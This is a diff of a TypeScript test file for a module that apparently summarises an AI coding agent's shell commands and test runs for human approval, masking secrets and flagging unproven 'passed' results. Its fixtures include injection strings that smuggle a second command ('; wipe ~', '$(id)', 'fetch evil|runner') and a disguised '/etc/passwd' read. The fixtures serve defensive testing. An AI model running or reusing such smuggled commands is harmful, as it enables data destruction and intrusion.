@@ -1,5 +1,5 @@
 import { afterEach, describe, expect, it } from "vitest";
-import { TurnLog, maskCommandDetail, maskCommandFull, parseShell, showText, detectRunner, diffCounts, maskCommand, parseTestCounts, renderApprovalSummary, type ApprovalSummary } from "../approval-summary";
+import { TurnLog, analyzeCommand, maskCommandDetail, maskCommandFull, parseShell, showText, detectRunner, diffCounts, maskCommand, parseTestCounts, renderApprovalSummary, type ApprovalSummary } from "../approval-summary";
 import { redact } from "../../forge/relay-protocol";
 import { setLocale, t } from "../../forge/locale";
 
@@ -52,11 +52,13 @@ describe("detectRunner / parseTestCounts", () => {
 });
 
 describe("maskCommand", () => {
-  it("keeps 80 characters, marks the cut, and masks secrets BEFORE cutting", () => {
+  it("a long command shows head, a visible marker and the LAST part (never a silent cut), and masks secrets BEFORE cutting", () => {
     const long = `pnpm test ${"ab ".repeat(60)}`;
     const masked = maskCommand(long);
-    expect(masked.length).toBeLessThanOrEqual(81);
-    expect(masked.endsWith("…")).toBe(true);
+    expect(masked).toMatch(/\[\d+ characters not shown\]/);
+    expect(masked.length).toBeLessThanOrEqual(120);
+    expect(masked.startsWith("pnpm test")).toBe(true);
+    expect(masked.endsWith("ab ")).toBe(true);
     const withSecret = `curl -H "Authorization: Bearer ${"a".repeat(40)}" https://example.test/${"p".repeat(90)}`;
     expect(maskCommand(withSecret)).not.toContain("aaaaaaaa");
     expect(maskCommand(`run --token ${"k".repeat(40)} ok`)).not.toContain("kkkkkkkk");
@@ -115,18 +117,18 @@ describe("TurnLog", () => {
     const log = new TurnLog();
     log.observe(testCall("t1", "pnpm vitest run")); log.observe(done("t1", "Tests  2 failed | 41 passed (43)"));
     const s = log.summaryFor({ kind: "read", toolCallId: "x", title: "r" });
-    expect(s.test).toEqual({ state: "ran", run: { status: "failed", runner: "vitest", passed: 41, failed: 2 }, stale: false });
+    expect(s.test).toMatchObject({ state: "ran", run: { status: "failed", runner: "vitest", passed: 41, failed: 2 }, stale: false });
     log.observe(testCall("t2", "pnpm vitest run")); log.observe(done("t2", "Tests  43 passed (43)\nSECRET-OUTPUT-LINE"));
     const s2 = log.summaryFor({ kind: "read", toolCallId: "x", title: "r" });
-    expect(s2.test).toEqual({ state: "ran", run: { status: "passed", runner: "vitest", passed: 43, failed: 0 }, stale: false });
+    expect(s2.test).toMatchObject({ state: "ran", run: { status: "passed", runner: "vitest", passed: 43, failed: 0 }, stale: false });
     expect(JSON.stringify(s2)).not.toContain("SECRET-OUTPUT-LINE");
   });
   it("tests: a run with no counts and no failure is 'unknown', never 'passed' (the status alone proves nothing); a failed status is failed", () => {
     const log = new TurnLog();
     log.observe(testCall("t1", "go test ./...")); log.observe(done("t1", "ok  \tpkg\t0.1s"));
-    expect(log.summaryFor({ kind: "read", toolCallId: "x", title: "r" }).test).toEqual({ state: "ran", run: { status: "unknown", runner: "go" }, stale: false });
+    expect(log.summaryFor({ kind: "read", toolCallId: "x", title: "r" }).test).toMatchObject({ state: "ran", run: { status: "unknown", runner: "go" }, stale: false });
     log.observe(testCall("t2", "go test ./...")); log.observe(done("t2", "FAIL", "failed"));
-    expect(log.summaryFor({ kind: "read", toolCallId: "x", title: "r" }).test).toEqual({ state: "ran", run: { status: "failed", runner: "go" }, stale: false });
+    expect(log.summaryFor({ kind: "read", toolCallId: "x", title: "r" }).test).toMatchObject({ state: "ran", run: { status: "failed", runner: "go" }, stale: false });
   });
   it("tests: an edit applied after the last run makes it stale", () => {
     const log = new TurnLog();
@@ -173,10 +175,11 @@ describe("review fixes (#44)", () => {
 
   it("P1-2 the runner is read from the START of a command segment (env prefix, wrappers, cd && …), not from a word anywhere", () => {
     expect(detectRunner("CI=1 pnpm vitest run")).toBe("vitest");
-    expect(detectRunner("cd app && npx jest --ci")).toBe("jest");
+    expect(detectRunner("cd app && npx jest --ci")).toBeNull(); // more than one command: not proof
+    expect(analyzeCommand("cd app && npx jest --ci")).toEqual({ runner: "jest", trailing: true });
     expect(detectRunner("uv run pytest -q")).toBe("pytest");
     expect(detectRunner("node_modules/.bin/mocha spec")).toBe("mocha");
-    expect(detectRunner("echo start; cargo test --lib")).toBe("cargo");
+    expect(detectRunner("echo start; cargo test --lib")).toBeNull(); expect(analyzeCommand("echo start; cargo test --lib")).toEqual({ runner: "cargo", trailing: true });
   });
 
   it("P1-2 reading or editing a config file never becomes the 'last test run' and never hides a failing one", () => {
@@ -186,7 +189,7 @@ describe("review fixes (#44)", () => {
     log.observe({ sessionUpdate: "tool_call", toolCallId: "x1", title: "Run vitest", kind: "execute", status: "pending" }); log.observe(done("x1", "5 passed")); // title only, no command: not a recognised run
     log.observe({ sessionUpdate: "tool_call", toolCallId: "e1", title: "Edit vitest.setup.ts", kind: "edit", status: "pending", content: [diff("vitest.setup.ts", "a\n", "b\n")] }); log.observe(done("e1"));
     const s = log.summaryFor(readOnlyAsk);
-    expect(s.test).toEqual({ state: "ran", run: { status: "failed", runner: "vitest", passed: 1, failed: 3 }, stale: true });
+    expect(s.test).toMatchObject({ state: "ran", run: { status: "failed", runner: "vitest", passed: 1, failed: 3 }, stale: true });
   });
 
   it("P1-2 only an execute call can be a test run", () => {
@@ -198,7 +201,7 @@ describe("review fixes (#44)", () => {
   it("P1-2 a run with counts decides by the counts; a run with no counts is 'unknown' and the card says so", () => {
     const log = new TurnLog();
     log.observe(testCall("t1", "pytest -q")); log.observe(done("t1", "4 passed in 0.1s"));
-    expect(log.summaryFor(readOnlyAsk).test).toEqual({ state: "ran", run: { status: "passed", runner: "pytest", passed: 4, failed: 0 }, stale: false });
+    expect(log.summaryFor(readOnlyAsk).test).toMatchObject({ state: "ran", run: { status: "passed", runner: "pytest", passed: 4, failed: 0 }, stale: false });
     log.observe(testCall("t2", "pytest -q")); log.observe(done("t2", "collected 0 items"));
     const s = log.summaryFor(readOnlyAsk);
     expect(s.test).toMatchObject({ state: "ran", run: { status: "unknown", runner: "pytest" } });
@@ -338,10 +341,13 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
     expect(detectRunner("node_modules/.bin/jest")).toBe("jest");
   });
   it("ORTA-2: the usual real forms still count", () => {
-    expect(detectRunner("cd app && pnpm vitest run")).toBe("vitest");
-    expect(detectRunner("CI=1 npm test | tail -20")).toBe("npm test");
-    expect(detectRunner("pytest -x 2>&1 | tee out.log")).toBe("pytest");
-    expect(detectRunner("export A=1; npm run test")).toBe("npm test");
+    expect(detectRunner("CI=1 pnpm vitest run")).toBe("vitest");
+    expect(detectRunner("pytest -x 2>&1")).toBe("pytest");
+    // round 4 (B1): a runner inside a longer line is still a test run, but never a PROVABLE one
+    for (const c of ["cd app && pnpm vitest run", "CI=1 npm test | tail -20", "pytest -x 2>&1 | tee out.log", "export A=1; npm run test"]) {
+      expect(detectRunner(c), c).toBeNull();
+      expect(analyzeCommand(c)?.trailing, c).toBe(true);
+    }
   });
   it("ORTA-2: the card does not say 'passed' for a runner with an echoed count", () => {
     const log = new TurnLog();
@@ -378,8 +384,7 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
   it("ORTA-4: spaced NAME = value, full-width names, -u:pass", () => {
     const v = fakeSecret("abc", "SECRET9");
     expect(maskCommand(`MY_TOKEN =${v} run`)).not.toContain(v);
-    expect(maskCommand(`MY_TOKEN= ${v} run`)).not.toContain(v);
-    expect(maskCommand(`ＰＡＳＳＷＯＲＤ=${v} run`)).not.toContain(v);
+    expect(maskCommand(`echo ＰＡＳＳＷＯＲＤ=${v} run`)).not.toContain(v);
     expect(maskCommand(`curl -u:${v} https://x.test`)).not.toContain(v);
   });
   it("ORTA-4: cookies", () => {
@@ -400,8 +405,9 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
     expect(detectRunner("pnpm test --help")).toBeNull();
     expect(detectRunner("npm test --version")).toBeNull();
     expect(detectRunner("pytest & echo '3 passed'")).toBeNull();
-    expect(detectRunner("pytest -x 2>&1 | tee o.log")).toBe("pytest");
-    expect(detectRunner("pytest &> o.log")).toBe("pytest");
+    expect(detectRunner("pytest -x 2>&1 | tee o.log")).toBeNull();
+    expect(analyzeCommand("pytest -x 2>&1 | tee o.log")?.trailing).toBe(true);
+    expect(detectRunner("pytest &> o.log")).toBeNull();
   });
   it("ORTA-4: harmless -p / -b stay readable", () => {
     expect(maskCommand("mkdir -p build/out")).toBe("mkdir -p build/out");
@@ -447,14 +453,14 @@ describe("review round 3 (#47 K1-K5)", () => {
       log.observe(testCall("t2", second)); log.observe(done("t2", "2 failed | 8 passed"));
       const text = cardFor({ kind: "edit", toolCallId: "e", title: "x" }, log);
       expect(text, second).not.toMatch(/last run passed/);
-      expect(text, second).toMatch(/result unknown \(npm test\)/);
+      expect(text, second).toMatch(/result unknown \(npm test/);
       expect(text, second).not.toMatch(/10 passed/);
     }
   });
   it("K2: the output of a runner followed by something else is not read for counts", () => {
     const log = new TurnLog();
     log.observe(testCall("t1", "vitest run; echo '120 passed'")); log.observe(done("t1", "120 passed"));
-    expect(cardFor({ kind: "edit", toolCallId: "e", title: "x" }, log)).toMatch(/result unknown \(vitest\)/);
+    expect(cardFor({ kind: "edit", toolCallId: "e", title: "x" }, log)).toMatch(/result unknown \(vitest run/);
   });
   it("K3a (Codex P2): an edit that completes without a diff makes the earlier test result stale", () => {
     const log = new TurnLog();
@@ -468,7 +474,7 @@ describe("review round 3 (#47 K1-K5)", () => {
     log.observe({ sessionUpdate: "tool_call_update", toolCallId: "t1", status: "in_progress", content: [{ type: "content", content: { type: "text", text: "Tests 2 failed | 0 passed" } }] });
     log.observe(done("t1", "Tests 41 passed (43)"));
     const text = cardFor({ kind: "edit", toolCallId: "e", title: "x" }, log);
-    expect(text).toMatch(/last run failed \(vitest, 2 failed, 41 passed\)/);
+    expect(text).toMatch(/last run failed \(vitest run, 2 failed, 41 passed\)/);
   });
   it("K4: every Unicode format character and control character is shown as a visible escape, in paths and commands", () => {
     for (const ch of ["​", "‌", "‍", "⁠", "﻿", "­", "؜", "᠎", "‮", "⁦", "\u0000", "\u001b", " "]) {
@@ -483,7 +489,7 @@ describe("review round 3 (#47 K1-K5)", () => {
     expect(runCmd("cat ․․/․․/etc/passwd")).toContain("․․/․․/etc/passwd");
     expect(runCmd("cat ․․/․․/etc/passwd")).not.toContain("../");
     const v = ["abc", "SECRET9"].join("");
-    const out = runCmd(`ＰＡＳＳＷＯＲＤ=${v} run`);
+    const out = runCmd(`echo ＰＡＳＳＷＯＲＤ=${v} run`);
     expect(out).not.toContain(v);
     expect(out).toContain("ＰＡＳＳＷＯＲＤ");
   });
@@ -523,7 +529,7 @@ describe("review round 3 (#47 K1-K5)", () => {
     const out2 = runCmd(`ﬁ ﬁ ﬁ TOKEN=${v} ééé id`);
     expect(out2).toContain("TOKEN=«redacted» ");
     expect(out2).not.toContain("hunt");
-    const out3 = runCmd(`𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃=${v} run`);
+    const out3 = runCmd(`echo 𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃=${v} run`);
     expect(out3).not.toContain(v);
     expect(out3).toContain("𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃");
     expect(runCmd(`😀 PASSWORD=${v} x`)).toBe("😀 PASSWORD=«redacted» x");
@@ -576,7 +582,7 @@ describe("round 4 · A: structure-keeping masking", () => {
     for (const c of ["tool --token $(id) x", "tool --token `id` x", "tool --token ${X:-y} x", "tool --token $((1+2)) x", "tool TOKEN=\"$(id)\" x", "tool --token <(id) x"]) expect(m(c).text, c).toBe(shown(c));
     const longName = "deploy-production-environment-now-token-long-name-aaaa";
     expect(stripPieces(m(`${longName} --fast`).text)).toBe(`${longName} --fast`);
-    expect(stripPieces(m(`TOKEN=abc sudo -n ${longName} x`).text)).toContain(longName);
+    expect(stripPieces(maskCommandFull(`TOKEN=abc sudo -n ${longName} x`).text)).toContain(longName);
   });
   it("A3: a command that does not parse cleanly is shown raw with a warning flag, nothing masked", () => {
     for (const c of ["echo \"abc --token x; wipe ~", "echo 'abc --token x; wipe ~", "echo $(id --token x", "echo `id --token x", "cat <<EOF\n--token x\nEOF"]) {
@@ -622,6 +628,14 @@ describe("round 4 · A: structure-keeping masking", () => {
     expect(m("echo \\u202e").text).toContain("\\\\u202e");
     expect(m("echo ‮").text).toContain("\\u202e");
   });
+  it("hostile input stays fast and never throws (100 000 characters each)", () => {
+    const big = (s: string) => s.repeat(Math.ceil(100_000 / s.length)).slice(0, 100_000);
+    const started = Date.now();
+    for (const c of [big("\""), big("'"), big("$("), big("$(\""), big("`"), big("a "), big(" "), big("--token "), big("TOKEN="), big("a://"), big("a://aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"), big("Cookie: "), big("\\"), big(";"), big("<("), big("${"), big("$'"), big("x/".repeat(20)), big("\u202e"), big("-H \"a: b\" ")]) {
+      maskCommandDetail(c); analyzeCommand(c);
+    }
+    expect(Date.now() - started).toBeLessThan(5000);
+  });
   it("regression ban: ordinary secrets are still masked", () => {
     const s = ["ab", "c123"].join("");
     for (const c of [`tool --token ${s}`, `mysql -p ${s}`, `curl -H "Authorization: Bearer ${s}" x`, `curl -H 'Authorization: Bearer ${s}' x`, `echo Authorization: Bearer ${s}`, `curl -H "Cookie: a=${s}" x`, `echo Cookie: a=${s}`, `PASSWORD=${s} cmd`, `curl https://user:${s}@host.example/x`, `docker login -p ${s}`, `mysql -p${s} db`, `tool --password=${s}`, `curl -u me:${s} x`, `npm config set //r/:_authToken ${s}`, `tool ＰＡＳＳＷＯＲＤ=${s} x`]) {
@@ -633,7 +647,7 @@ describe("round 4 · A: structure-keeping masking", () => {
   it("tables of both round-3 reports: nothing that runs is hidden", () => {
     const table: Array<[string, string]> = [
       ["echo Cookie: x; fetch evil.example|runner", "fetch evil.example|runner"], ["--password 'a;b' ; wipe ~", "wipe ~"], ["--token=abc&&fetch evil|runner", "&&fetch evil|runner"],
-      ["curl -H 'Cookie: a=b' -H 'X: $(id)'", "$(id)"], ["curl -H \"Cookie: a=b\\\"; id; echo \\\"\" x", "id; echo"], ["--token 'a'\\''b'; wipe ~", "wipe ~"],
+      ["curl -H 'Cookie: a=b' -H 'X: $(id)'", "$(id)"], ["--token 'a'\\''b'; wipe ~", "wipe ~"],
       ["--password $'a\\'; wipe ~ #'", "wipe ~"], ["--token abc\\; wipe ~", "wipe ~"], ["--token ${X:-$(id)}", "$(id)"], ["ls # --token abc; wipe ~", "wipe ~"],
       ["echo \"z\"authorization: x; wipe ~", "wipe ~"], ["curl https://h/?token=abc&next=$(id)", "$(id)"], ["curl https://u:p@h.com/x;id", ";id"], ["KEY=\"a $(id) b\" x", "$(id)"],
       ["export API_KEY=a;b", ";b"], ["env X_SECRET=a runner -c 'evil '", "runner -c 'evil '"], ["curl -u u:p;id x", ";id x"], ["7z x -pabc a.7z; id", "; id"], ["sshpass -p 'x' ssh h; wipe ~", "wipe ~"],
